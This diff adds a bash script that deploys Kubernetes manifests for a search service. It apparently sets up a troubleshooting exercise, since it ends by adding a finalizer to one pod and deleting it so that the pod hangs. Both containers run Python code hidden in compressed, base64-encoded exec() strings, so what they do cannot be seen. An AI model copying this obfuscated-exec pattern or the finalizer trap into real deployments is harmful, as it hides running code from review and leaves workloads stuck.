@@ -1,0 +1,174 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+NS=discovery
+
+kubectl apply --server-side --field-manager=discovery-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: discovery
+  labels:
+    team: search
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: search-index
+  namespace: discovery
+  labels:
+    app.kubernetes.io/name: search-index
+spec:
+  clusterIP: None
+  selector:
+    app.kubernetes.io/name: search-index
+  ports:
+  - name: query
+    port: 9200
+    targetPort: query
+---
+apiVersion: apps/v1
+kind: StatefulSet
+metadata:
+  name: search-index
+  namespace: discovery
+  labels:
+    app.kubernetes.io/name: search-index
+    app.kubernetes.io/part-of: catalog-search
+spec:
+  serviceName: search-index
+  replicas: 3
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: search-index
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: search-index
+        app.kubernetes.io/part-of: catalog-search
+    spec:
+      terminationGracePeriodSeconds: 10
+      containers:
+      - name: index
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNptU11v2jAUfc+vsCwh2RMEWLWHIfWBDVT60A9BJk2apsiNL4nXJM58DbSb9t93nQCjDL/Evl8+PufEVI11nhXeNzGC24KLTBf6gbY+7C0edk7V2laHE5q8VmUUPT7M2DVVxVBvjbN1nIMXnKLp/fRuzvuMIyiXFQNTa3gZjLiMHpahxdReUFnssCkNtQyodiy/DcbfJTNrdjkVG9Qmp5hkUCKwUbRaTJez1X7eOYw2mX5++HKfBCRXXMpoNk2mFxDf3s/mX9PZ7TIUDrfKDUvzNGxBE2RtM6SmjoI4fMJ14/EoLAJ31W5kRFMr9QzaOBThoj6DF4M+tc/XiduAjBoXGnkPJ8w2UJs6Z+0dTHnWQ856LJDSZ6FZ9tm63GDxfysWymnW08OeZqVVGjQTtCWUmwpqj/LfICK7zzqS+qEAz6ZGUVYqRLYQJ0aIPymERZI8LuHnBtAv6MElODmJGC0Na5qU3swTgVCu99GwSLcQiRvlixi9ch53xheCDwtQpS9+8ZPisJ6sfiVen7h95sdEUPZiWfBlrDdVg+I3bzngk+6BvDAe6XAmEEnzYST/SJI6sxqEPE5tYSLUOnWAja0RxPsg4Jt8SBNwDaTmWWq3NiXEO2c8iICOiDxQU9o8rQBR5dDy02fv1MmzG2KbWA+V6G0jjskTfR1kYLak6ur2Jpkv7/aSBbcg5K3EjJ7IstJiG9z74Y3sZ0KfXYHFxmu7q1lmq6YED6G3bT1vIk+n5GJiM7il++/j7iP2pyPM8KK3TiU/BYRkI2cAma3Z5CMxffG2UwcmhSPmqTXYcNXGhOD0c4ZuetpCdpXp2joISRn9BW1ddo4=')))"]
+        env:
+        - name: POD_NAME
+          valueFrom:
+            fieldRef:
+              fieldPath: metadata.name
+        - name: SHARD_COUNT
+          value: "3"
+        - name: INDEX_DIR
+          value: /var/lib/index
+        ports:
+        - name: query
+          containerPort: 9200
+        readinessProbe:
+          httpGet:
+            path: /healthz
+            port: query
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 256Mi
+        volumeMounts:
+        - name: index-data
+          mountPath: /var/lib/index
+  volumeClaimTemplates:
+  - metadata:
+      name: index-data
+    spec:
+      accessModes: ["ReadWriteOnce"]
+      storageClassName: standard
+      resources:
+        requests:
+          storage: 1Gi
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: search-api
+  namespace: discovery
+  labels:
+    app.kubernetes.io/name: search-api
+spec:
+  selector:
+    app.kubernetes.io/name: search-api
+  ports:
+  - name: http
+    port: 80
+    targetPort: http
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: search-api
+  namespace: discovery
+  labels:
+    app.kubernetes.io/name: search-api
+    app.kubernetes.io/part-of: catalog-search
+spec:
+  replicas: 2
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: search-api
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: search-api
+        app.kubernetes.io/part-of: catalog-search
+    spec:
+      containers:
+      - name: api
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNp1UsGO2jAQvecrLEtITkWzqKcV0h62LVr2sAuCaK+RwRPirrFTj4HSqv/eGQIUIdaKFM/MG9vz3rPrNsQkmpTaAiFuIWa2S/3A4E/7gKcd2pXX7hyF5TukLHt9fBmJB4IV4Lc2Bl+sICn5OJ1WXJJ9IXXbyjx7G80+wFFl/jx5ZaiBLUGnk1lJWOuTusZziYH3g/uBzPNsPJmXN46dTr6fru8eyukmYPJ6DYr6smzpNKIYq4v5i68aYVyW0xn83ACmsfbGQcyHmaBloBYmVE+jUiG4+pjlZWvBmaLVqSkw6ZhwZ1Oj5F0D2qXmt8xFiB9hImizlxfH8VoEs6e5FjK8y3MBHMJNGAtWmM26RfVH8ix2CXIomAHiiiZDGzwliGmKmQcKmLq/OfG2DIY4OZ97eCaCN1UEbINHUF8Gg1t1ms5AVPJb8Al8+lzuWzgK7uxSJ7r0jp8mr5r/9+L1vbvaOih20SZQPBwpdeLehVW1BkS9goMAffFJX7DWkpwka+fSovupYzR/fipHs5e+cHq9MJoah2yZCn7ZpAZkhzay2WQPBX0HAv1KBC+GPSNFT6iOyQN97MC8L2q3weahjBvIs0sLlQ3rSe3so/khp5SU575x3iGrOkTgYp79A32xFeA=')))"]
+        env:
+        - name: APP_NAME
+          value: search-api
+        - name: APP_VERSION
+          value: 5.3.2
+        - name: PORT
+          value: "8080"
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          httpGet:
+            path: /healthz
+            port: http
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+EOF
+
+kubectl -n "$NS" rollout status statefulset/search-index --timeout=240s
+kubectl -n "$NS" rollout status deployment/search-api --timeout=180s
+
+kubectl -n "$NS" patch pod search-index-1 --type=merge -p '{"metadata":{"finalizers":["search.platform.internal/shard-handoff"]}}'
+kubectl -n "$NS" delete pod search-index-1 --wait=false
